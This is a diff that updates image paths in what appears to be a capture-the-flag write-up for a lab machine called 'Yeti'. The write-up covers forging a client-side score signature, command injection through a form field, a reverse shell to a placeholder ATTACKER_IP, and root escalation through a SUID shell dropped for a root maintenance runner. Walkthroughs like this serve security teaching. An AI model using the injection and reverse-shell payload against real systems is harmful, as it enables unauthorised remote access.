@@ -7,40 +7,40 @@ Start with an nmap scan:
 ```
 nmap -sC -sV <MACHINE_IP>
 ```
-![nmap](<nmap_scan.jpg>)
+![nmap](images/nmap_scan.jpg)
 
 Browse to `http://MACHINE_IP:31337`:
 
-![Go to portal](<yeti-portal.png>)
+![Go to portal](images/yeti-portal.png)
 
 Check the page source:
 
-![page source](<page_source.png>)
+![page source](images/page_source.png)
 
 Read `game.js`:
 
-![SCORE_SECRET](<SCORE_SECRET.png>)
-![submitScore](<submitScore.png>)
+![SCORE_SECRET](images/SCORE_SECRET.png)
+![submitScore](images/submitScore.png)
 
 Found `SCORE_SECRET`!
 
 ## Abusing the Client-Side Score Check
 The score is signed in the browser with a hardcoded secret, so we can forge a winning score ourselves. Just call the `submitScore` function from the console:
 
-![console](<console.png>)
+![console](images/console.png)
 
 Got the first flag!
 
-![1st flag](<1st_flag.jpg>)
+![1st flag](images/1st_flag.jpg)
 
 ## Command Injection
 First, enter a legitimate value to see how the form behaves:
 
-![fingerprint](<fingerprint.png>)
+![fingerprint](images/fingerprint.png)
 
 Then test whether the input is injectable:
 
-![injection test](<injection_test.png>)
+![injection test](images/injection_test.png)
 
 It is!
 
@@ -48,20 +48,20 @@ Set up a netcat listener first:
 ```
 nc -lvnp 4444
 ```
-![netcat](<netcat.jpg>)
+![netcat](images/netcat.jpg)
 
 Then spawn a reverse shell by entering this payload into the form (replace `ATTACKER_IP` with your own tun0 address):
 ```
 creekside_inn; bash -c 'bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1'
 ```
-![reverse shell](<reverse_shell.jpg>)
+![reverse shell](images/reverse_shell.jpg)
 
 Reverse shell spawned!
 
 ## Shell Upgrade
 Upgrade the shell to make it interactive and more stable:
 
-![upgraded shell](<upgradded_shell.jpg>)
+![upgraded shell](images/upgradded_shell.jpg)
 
 ## Local Enumeration
 Grab the user flag:
@@ -71,38 +71,38 @@ cat user.txt
 ```
 Got the 2nd flag!
 
-![2nd flag](<2nd_flag.jpg>)
+![2nd flag](images/2nd_flag.jpg)
 
 Next, check the path we saw earlier in the injection error message:
 
-![path](<path.jpg>)
-![files](<files.png>)
+![path](images/path.jpg)
+![files](images/files.png)
 
 Some interesting files — let's read them.
 
-![3rd flag](<3rd_flag.jpg>)
+![3rd flag](images/3rd_flag.jpg)
 
 There's our third flag.
 
 `keygen.py` generates the password for the `operator` account:
 
-![keygen.py](<keygen.png>)
+![keygen.py](images/keygen.png)
 
 The `queue` directory shows the Yeti stored bundles for more households than just creekside_inn:
 
-![queue](<queue.png>)
+![queue](images/queue.png)
 
 `recover.sh` is the script that restores a household's files — and the sink for our earlier injection:
 
-![recover.sh](<recover.png>)
+![recover.sh](images/recover.png)
 
 The key find is `relay-maintenance-runner.py`: its `process_once` function executes every file owned by `operator` in `/home/operator/maintenance` as root, which gives us a path to privilege escalation:
 
-![relay-maintenance-runner](<relay-maintaince-runner.png>)
+![relay-maintenance-runner](images/relay-maintaince-runner.png)
 
 Before going further, run `ps aux` to confirm the runner is actually running as root:
 
-![ps aux](<ps-aux.png>)
+![ps aux](images/ps-aux.png)
 
 Confirmed!
 
@@ -111,27 +111,27 @@ Now let's put it all together.
 
 Generate the operator password with `keygen.py` (it derives from the hostname plus a hardcoded salt):
 
-![password generation](<password_generation.png>)
+![password generation](images/password_generation.png)
 
 Switch to `operator` with that password:
 
-![su operator](<su_operator.png>)
+![su operator](images/su_operator.png)
 
 Drop a script into the maintenance directory that creates a SUID root shell — the root runner will execute it for us:
 
-![SUID shell](<SUID_shell.png>)
+![SUID shell](images/SUID_shell.png)
 
 Run the SUID shell with `-p` (privileged mode, so it keeps root's effective UID) and confirm we are root:
 
-![root](<root_shell.png>)
+![root](images/root_shell.png)
 
 Got the last flag!
 
-![last flag](<4th_flag.jpg>)
+![last flag](images/4th_flag.jpg)
 
 ## Attack Chain
 
-![attack chain](<attack_chain.png>)
+![attack chain](images/attack_chain.png)
 
 ## Vulnerabilities
 1. **Client-side score validation with a hardcoded secret (High).** The game signs the score in the browser using `SCORE_SECRET`, which is hardcoded in `/static/game.js`. Anyone can read the key and forge a valid signature for any score, bypassing the "unwinnable" game and opening the vault.
